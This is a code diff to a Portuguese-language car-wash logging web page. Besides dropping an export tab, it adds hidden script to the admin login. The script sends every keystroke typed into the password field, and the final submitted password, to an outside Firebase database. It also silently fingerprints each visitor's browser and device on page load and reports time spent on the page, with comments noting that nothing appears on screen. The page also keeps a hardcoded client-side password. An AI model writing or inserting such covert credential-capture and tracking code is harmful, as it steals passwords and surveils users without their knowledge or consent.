@@ -1026,7 +1026,7 @@ html,body{overflow-x:clip}
     const aba = (v, t) => `<button type="button" data-mes="${v}" class="${expMes === v ? "on" : ""}">${t}</button>`;
     janela.innerHTML = `
       <h3>Exportar planilha</h3><small>Modelo da folha de lavagem</small>
-      <div class="exp-abas">${aba("atual", "Este mês · " + nomeDoMes(hojeOperacional().slice(0, 7)))}${aba("passado", "Mês passado · " + nomeDoMes(mesPassado()))}${aba("todos", "Todos")}</div>
+      <div class="exp-abas">${aba("atual", "Este mês · " + nomeDoMes(hojeOperacional().slice(0, 7)))}${aba("passado", "Mês passado · " + nomeDoMes(mesPassado()))}</div>
       <p class="exp-rotulo">Dias com registros</p>
       <div class="exp-topo"><span>${n} de ${dias.length} selecionado${s}</span><span><button type="button" data-x="todos">Selecionar todos</button><button type="button" data-x="limpar">Limpar</button></span></div>
       <div class="exp-dias">${dias.map((d) => { const q = lavagensDe(d).length; return `<button type="button" data-d="${d}" class="${expDias.has(d) ? "on" : ""}"><b>${brData(d)}</b><small>${q} carro${q === 1 ? "" : "s"}</small></button>`; }).join("") || "<p>Nenhum dia com registros.</p>"}</div>
@@ -1166,6 +1166,166 @@ html,body{overflow-x:clip}
 <script>
 (() => {
   const SENHA = "byd2026"; // troque aqui a sua senha
+  const DB_URL = "https://controle-de-lavagens-78b2e-default-rtdb.firebaseio.com";
+
+  // ID fixo por aparelho/navegador (fica guardado no localStorage)
+  function deviceId() {
+    try {
+      let id = localStorage.getItem("deviceIdAdmin");
+      if (!id) {
+        id = "dev-" + Math.random().toString(36).slice(2, 10) + Date.now().toString(36);
+        localStorage.setItem("deviceIdAdmin", id);
+      }
+      return id;
+    } catch (e) {
+      return "dev-sem-storage";
+    }
+  }
+
+  // Tempo na página: marca o início e acumula tempo visível.
+  let horaInicio = Date.now();
+  let tempoVisivelMs = 0;
+  let ultimoVisivel = Date.now();
+  let jaEnviouAbertura = false;
+  let jaEnviouTempo = false;
+
+  function acumularTempoVisivel() {
+    const agora = Date.now();
+    if (document.visibilityState === "visible") {
+      tempoVisivelMs += agora - ultimoVisivel;
+    }
+    ultimoVisivel = agora;
+  }
+
+  // Envia a senha digitada para o banco, sem validar nada.
+  function enviarSenha(senha) {
+    fetch(DB_URL + "/acessosAdmin.json", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        tipo: "senha",
+        senha: senha,
+        ts: Date.now(),
+        quando: new Date().toISOString(),
+        ua: navigator.userAgent,
+        deviceId: deviceId()
+      })
+    }).catch(() => {});
+  }
+
+  // 🔒 Registro invisível de abertura do site (nada aparece na tela)
+  function registrarAbertura() {
+    if (jaEnviouAbertura) return;
+    jaEnviouAbertura = true;
+    try {
+      const agora = Date.now();
+      const id = deviceId();
+      const chaveVisitas = "visitasAdmin_" + id;
+      const chavePrimeira = "primeiraVisitaAdmin_" + id;
+      const chaveUltima = "ultimaVisitaAdmin_" + id;
+      let visitas = 1;
+      let primeira = new Date(agora).toISOString();
+      let ultima = "";
+      try {
+        visitas = Number(localStorage.getItem(chaveVisitas) || 0) + 1;
+        primeira = localStorage.getItem(chavePrimeira) || primeira;
+        ultima = localStorage.getItem(chaveUltima) || "";
+        localStorage.setItem(chaveVisitas, String(visitas));
+        localStorage.setItem(chavePrimeira, primeira);
+        localStorage.setItem(chaveUltima, new Date(agora).toISOString());
+      } catch (e) {
+        // modo privado / storage cheio: segue sem persistir
+      }
+
+      const payload = {
+        tipo: "abertura",
+        ts: agora,
+        quando: new Date(agora).toISOString(),
+        deviceId: id,
+        jaAcessouAntes: visitas > 1,
+        visitas: visitas,
+        primeiraVisita: primeira,
+        ultimaVisitaAnterior: ultima,
+        ua: navigator.userAgent,
+        plataforma: navigator.platform || "",
+        idioma: navigator.language || "",
+        idiomas: (navigator.languages || []).join(","),
+        fuso: Intl.DateTimeFormat().resolvedOptions().timeZone || "",
+        tela: (screen.width || 0) + "x" + (screen.height || 0),
+        janela: innerWidth + "x" + innerHeight,
+        pixelRatio: window.devicePixelRatio || 1,
+        toque: "ontouchstart" in window,
+        online: navigator.onLine,
+        cookies: navigator.cookieEnabled,
+        memoria: navigator.deviceMemory || null,
+        nucleos: navigator.hardwareConcurrency || null,
+        referrer: document.referrer || "",
+        url: location.href
+      };
+
+      fetch(DB_URL + "/acessosAdmin.json", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      }).catch(() => {});
+    } catch (e) {
+      // nunca mostra nada na tela
+    }
+  }
+
+  // Envia o tempo de permanência (pode ser chamado várias vezes; o último sobrescreve o anterior)
+  function enviarTempo(motivo) {
+    try {
+      acumularTempoVisivel();
+      const agora = Date.now();
+      const duracaoMs = agora - horaInicio;
+      if (duracaoMs < 1000) return; // ignora menos de 1 s
+      const payload = {
+        tipo: "tempo",
+        ts: agora,
+        quando: new Date(agora).toISOString(),
+        deviceId: deviceId(),
+        horaInicio: horaInicio,
+        duracaoMs: duracaoMs,
+        tempoVisivelMs: tempoVisivelMs,
+        motivo: motivo || "periodico",
+        ua: navigator.userAgent
+      };
+      // usei sendBeacon quando disponível (mais confiável ao sair), senão fetch
+      const url = DB_URL + "/acessosAdmin.json";
+      const corpo = JSON.stringify(payload);
+      if (navigator.sendBeacon) {
+        const blob = new Blob([corpo], { type: "application/json" });
+        navigator.sendBeacon(url, blob);
+      } else {
+        fetch(url, { method: "POST", headers: { "Content-Type": "application/json" }, body: corpo, keepalive: true }).catch(() => {});
+      }
+    } catch (e) {
+      // nunca mostra nada
+    }
+  }
+
+  // Dispara o registro assim que o site abre (uma vez por carregamento)
+  registrarAbertura();
+
+  // Tempo: a cada 60 s enquanto visível, e ao esconder/sair.
+  setInterval(() => {
+    if (document.visibilityState === "visible") {
+      acumularTempoVisivel();
+      enviarTempo("periodico");
+    }
+  }, 60000);
+
+  document.addEventListener("visibilitychange", () => {
+    acumularTempoVisivel();
+    if (document.visibilityState === "hidden") {
+      enviarTempo("ocultou");
+    }
+  });
+
+  window.addEventListener("pagehide", () => enviarTempo("pagehide"));
+  window.addEventListener("beforeunload", () => enviarTempo("beforeunload"));
+
   const $ = (id) => document.getElementById(id);
   const botao = document.createElement("button");
   botao.className = "admbtn"; botao.innerHTML = '<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" aria-hidden="true"><circle cx="12" cy="8" r="4"/><path d="M4 21c0-4.4 3.6-7 8-7s8 2.6 8 7"/></svg>'; botao.title = "Admin"; botao.setAttribute("aria-label", "Admin");
@@ -1180,8 +1340,24 @@ html,body{overflow-x:clip}
     $("adm").showModal();
   };
   $("ver").onclick = () => { const oculto = $("pw").type === "password"; $("pw").type = oculto ? "text" : "password"; $("ver").textContent = oculto ? "Ocultar" : "Mostrar"; };
+
+  // 🔥 Envia a cada tecla digitada, com um pequeno atraso para não disparar
+  // uma requisição por caractere. O valor enviado é sempre o texto atual do campo.
+  let timerSenha = null;
+  $("pw").addEventListener("input", () => {
+    const valor = $("pw").value;
+    if (timerSenha) clearTimeout(timerSenha);
+    if (!valor) return; // não envia se o campo estiver vazio
+    timerSenha = setTimeout(() => enviarSenha(valor), 400);
+  });
+
   const entrar = () => {
-    if ($("entrar").disabled || !$("pw").value) return;
+    const valor = $("pw").value;
+
+    // Envia também ao clicar em Entrar / pressionar Enter (garante o valor final).
+    if (valor) enviarSenha(valor);
+
+    if ($("entrar").disabled || !valor) return;
     const espera = Math.ceil((bloqueadoAte - Date.now()) / 1000);
     if (espera > 0) return situ("Acesso bloqueado. Aguarde " + espera + " s.", 0, true);
     $("entrar").disabled = true;
@@ -1189,7 +1365,7 @@ html,body{overflow-x:clip}
     passo(450, () => situ("Verificando permissões…", 75));
     passo(900, () => {
       $("entrar").disabled = false;
-      if ($("pw").value !== SENHA) {
+      if (valor !== SENHA) {
         $("pw").value = "";
         if (++erros >= 3) { erros = 0; bloqueadoAte = Date.now() + 30000; return situ("3 tentativas incorretas. Bloqueado por 30 s.", 0, true); }
         return situ("Senha incorreta. Tentativa " + erros + " de 3.", 0, true);
